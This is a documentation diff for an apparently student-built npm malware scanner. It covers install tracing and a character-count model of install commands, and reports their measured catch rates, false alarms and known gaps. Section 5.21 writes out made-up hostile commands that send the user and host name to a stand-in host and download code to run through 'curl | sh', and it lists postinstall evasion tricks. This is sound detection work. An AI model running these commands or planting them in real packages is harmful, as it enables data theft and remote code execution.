@@ -25,8 +25,11 @@ same story in time order.
 | Install-script rule | `--script-rule` | 0 | 1 | v16 |
 | JavaScript count model | `--count-model` | 0 | 1 | v17 |
 | Code shapes for the count model | `--grammar` | 0 | 0 | v18 |
+| Install tracing | `--trace` | 0 | 1 | v19 |
+| Count model of install commands | `--script-model` | 0 | 1 | v19 |
 
-**Four of these are built, tested and off:** the k-nearest rules, the AST view, de-obfuscation and code shapes. None of
+**Four of these are built, tested and off:** the k-nearest rules, the AST view, de-obfuscation and code shapes. (A fifth idea, the
+keyword rule on files that an install script starts, is built and reported but has no vote, section 5.20.) None of
 them brought a gain on the six test sets. (De-obfuscation does help clearly on obfuscated code, section 5.14, which those sets
 do not measure.) They stay in the program because Stage 1 is not being optimised for one dataset: a general feature may pay off on
 other references. Be ready to say that at the fair, because "why did you build it and leave it off?" is a
@@ -400,13 +403,14 @@ fired on every one of the 58 base64-wrapped benign controls in T4, and ordinary 
 `child_process` plus network can trigger it (`docs/stage1-improvement-plan.md`). Exercise 1.2 shows
 a harmless status checker flagged by "network plus host name". New mode also has no benign veto.
 
-Known mode uses the install-script half of this rule since v16 (section 5.15).
+Known mode used the install-script half of this rule from v16 (section 5.15) until v19, when a count model took over its
+vote (section 5.21).
 
 ## 5.10 The two modes
 
 ```
 --mode known  =  -c 2 -n 1 -e 2 -x 1 -b 1 -t 0.70 -u 0.65 -s 0.50 -g 0.10 -G 0.07 -q 64 -M 256
-                 --script-rule 1 --count-model 1
+                 --script-rule 1 --count-model 1 --trace 1 --script-model 1
 --mode new    =  -c 0 -n 0 -e 0 -b 1 -t 0.50 -s 0.50, primitives on
 ```
 
@@ -416,18 +420,19 @@ Known mode uses the install-script half of this rule since v16 (section 5.15).
 | Views | raw and normalised | raw only |
 | References | malware and benign (`-B`; warns without it) | malware only |
 | Thresholds | 0.70 raw, 0.65 normalised, 0.50 scripts | 0.50 raw and scripts |
-| Extra signals | benign veto, install-script rule, count model | behavioural primitives in scripts and JavaScript |
-| Last measured | v18 (chapter 9) | v5 |
+| Extra signals | benign veto, install tracing, two count models (JavaScript and install commands) | behavioural primitives in scripts and JavaScript |
+| Last measured | v19 (chapter 9) | v5 |
 
 **What can flag a package in known mode today.** Any one of these is enough:
 
 1. a raw or normalised chunk within its threshold that is clearly closer to malware than to benign code;
 2. an install-script chunk within 0.50 of a known malicious one;
-3. an install script with a dangerous combination of behaviours (section 5.15);
+3. install commands that the malware counts predict better than the benign ones (section 5.21; with `--script-model 0` the
+   keyword rule of section 5.15 decides instead);
 4. a window of JavaScript that the malware counts predict clearly better than the benign ones (section 5.16).
 
 Points 1 and 2 need a relative among the references, points 3 and 4 do not. Only point 1 can be cancelled by the
-benign references.
+benign references. With tracing (section 5.20) all four also read the files and commands that an install script starts.
 
 Options after `--mode` override it (chapter 3, section 3.2). Known mode prints a warning when
 `-B` is missing, because without the veto its high thresholds flag a lot of benign code.
@@ -693,8 +698,11 @@ measured for that reason. Few packages have an install script at all: 2.8% of th
 v16 estimates about 3 more false alarms in 10,000 ordinary packages. That is an estimate, not a measurement.
 
 **Its limits.** The rule is a list of words. An attacker who moves the command into a `.js` file or writes it in another
-way avoids it. Of the 25 malware packages that Stage 1 still misses on the test sets, 24 do have an install script, one that
+way avoids it. Of the 25 malware packages that v16 to v18 missed on the test sets, 24 do have an install script, one that
 shows none of these combinations.
+
+**Since v19 the rule has no vote in known mode.** The count model of section 5.21 judges install commands instead. The rule still runs, and the report
+still shows its words and its opinion, because words are easier to read than a score. With `--script-model 0` it votes again.
 
 ## 5.16 The count model for JavaScript: `--count-model`
 
@@ -879,7 +887,7 @@ M2 halves the false alarms but loses 2.6 points of recall, more than the 1 point
 nothing changed: **no gain on this dataset**. The rules stay for other references. The tolerance also stays at 1 point:
 raising it now, so that M2 passes, would be fitting the rule to a result already seen.
 
-**Do not mix up two recalls.** 75.1% here and 98.6% in chapter 9 measure different things. Calibrate hides a package's whole name
+**Do not mix up two recalls.** 75.1% here and 98.7% in chapter 9 measure different things. Calibrate hides a package's whole name
 first, and the references keep only a few packages per code shape, so a hidden package often has no near copy left. Its recall
 is for comparing rules with each other, not a forecast.
 
@@ -904,6 +912,107 @@ problem of v10. So the raw and normalised views stay, and deeper layers stand ne
 model compares it with a **summary of all samples**: it cannot name a copy, but its cost does not grow with the number
 of references, and it needs none of them at scan time. That difference is what makes a light mode possible (chapter 10, section
 10.3).
+
+## 5.20 Install tracing: `--trace`
+
+### Problem
+
+npm runs `preinstall`, `install` and `postinstall` by itself, so malware likes to start there. Up to v18 Stage 1 read only that one line. Three
+simple tricks got past it:
+
+- `"postinstall": "node build.dat"`: the file is JavaScript, but it is not called `.js`, so no view ever read it;
+- `"postinstall": "sh setup.sh"`: the commands sit in a shell file, which nothing read;
+- `"postinstall": "npm run setup"`: the command sits one line further down in the same `package.json`.
+
+### Idea
+
+Follow the line to what it starts, and judge that.
+
+**Hardware picture: following a boot chain.** The reset vector holds one jump. Whoever inspects only the vector sees an address and nothing
+else. You follow it to the boot loader and from there to the image, and you inspect those.
+
+**Software reality.** Nothing is started. `trace_install()` only reads text (chapter 4, section 4.23):
+
+| The command | What the scanner does |
+|---|---|
+| starts a JavaScript file, whatever its name | the file is compared and counted like every `.js` file; the keyword rule reads it together with the local files it loads |
+| starts a shell file | its lines count as more install commands |
+| `npm run x`, `yarn x` | that script counts as more install commands |
+| anything else (`python setup.py`, a file that is not in the package) | one line in the report that says so. It never flags |
+
+It goes at most 3 steps deep, reads every file once and never leaves the package. The report lists all of it under `install_trace`.
+
+### What it changed
+
+The spec fixed the limits before the first run (`specs/stage1-install-tracing.md`), and the two halves came out differently (`experiments/v19/README.md`):
+
+- **Reading files under any name passed.** The same malware as `build.js` and as `build.dat` now gets the same verdict, the same scores and the same matches.
+  So tracing is on in known mode.
+- **The keyword rule on started JavaScript files failed, clearly.** It flags 99 of 591 harmless packages (16.8%, at most 33 were allowed) and catches 1 of 295 missed
+  malware packages (20 were needed). It is reported, but it has no vote.
+
+**Why it failed is worth knowing.** Harmless packages such as `ffmpeg-static` and `ngrok` download a program in their `postinstall` file. That is "uses the network and runs a command", exactly
+what the rule looks for. On one line of shell this combination is rare; in a whole JavaScript file it is ordinary. It is the watchdog of section 5.15 again, moved back to a busy bus.
+
+**An honest gap in that measurement.** Of the 295 malware packages, 87 only start a `.js` file, and the project's stored copies do not hold that command any more. The originals
+were not fetched. More malware could have been caught, but the rule would still have failed on the harmless side.
+
+**Its limits.** Tracing sees only what is in the package. A file that is downloaded or built during the install, a name that is put together from variables, or a Python
+program ends as "cannot be read". A command that tracing finds in a shell file can flag the package, but Stage 2 is not shown it: the chunks of the report hold only the install
+line itself. Shell files also cost false alarms, see the next section.
+
+## 5.21 The count model of install commands: `--script-model`
+
+### Problem
+
+The keyword rule of section 5.15 is a list of words that somebody wrote. `ping -c 1 $(hostname).example.com` sends the computer's name away and uses none of its network words.
+
+### Idea
+
+The idea of section 5.16 again, on another kind of text: count which character follows which in the install commands of malware and of harmless packages, and ask which of the
+two tables predicts a new command better.
+
+**Hardware picture: the same two branch predictors, warmed up on another instruction set.** The machine is the same (`count_model.c`), only the tables differ.
+
+**Software reality.** A symbol is one character here: 128 ASCII characters and one more for everything else, so 129. The model looks back 3 characters, a window is 64 characters, and any window above
+**0.0000** bits per character flags the package: malware's table only has to be the better one. Commands that only start a file or an `npm run` script are left out, because what
+they start is judged. The tables hold 24,096 runs and take 85 KB.
+
+The harmless side needed new data. v15 had searched npm by keyword, so v19 drew 100,000 package names at random: 667 of them have an install script worth
+counting. Half were counted, the other half only measured false alarms.
+
+### What it changed
+
+| | Limit, fixed before | Count model | Keyword rule |
+|---|---|---|---|
+| Missed malware packages with a script, caught | at least 183 of 207 | **185** (89.4%) | 173 |
+| Harmless packages of v15, flagged | at most 18 of 1,302 | **7** (0.5%) | 18 |
+| New harmless packages, flagged | at most 1% | **2 of 333** (0.6%) | 2 |
+
+It passed all three, so it is on in known mode and has the vote. It passed **narrowly**: 183 were needed.
+
+**Read the last row with care.** None of the 333 packages was counted, but 174 of them repeat a text that was, because many packages share the same
+install line. Among the 159 with a text of their own the same 2 are 1.3%, above the 1%. The spec counts packages, so the part passed; on texts it would not have.
+
+### The gap you must know
+
+**The model does not recognise "download and run".** Made-up commands, scored after the measurement:
+
+| Command | Score | Model | Keyword rule |
+|---|---|---|---|
+| `curl http://example.invalid/$(whoami)/$(hostname)` | 1.03 | flags | flags |
+| `ping -c 1 $(hostname).example.invalid` | 0.28 | flags | – |
+| `curl -s http://example.invalid/x \| sh` | −0.98 | **–** | flags |
+
+**Why:** both sides must give the same number of characters, and there is little harmless text. So every malware script is cut to its first 19 characters. (Equal amounts matter,
+because a table that has seen more text predicts everything a little better.) The model has seen how thousands of `curl` lines *start*, and never the `| sh` at their end. In hardware terms, the capture buffer was too short, and the
+trigger event lies behind its edge.
+
+Nothing was changed after this was found, because the spec forbids changes after a result. That is a rule worth defending: whoever repairs the model until the test looks good
+no longer has a test. What to do about it is an open decision (chapter 10, section 10.6).
+
+**The other cost: shell files.** Of 49 harmless packages whose install script starts a shell file, 12 are now flagged; before v19 none was. A setup script of 50 lines gives a window of 64 characters many
+chances to look odd. Such packages are rare, about 2% of the harmless packages with an install script.
 
 ## Exercises
 
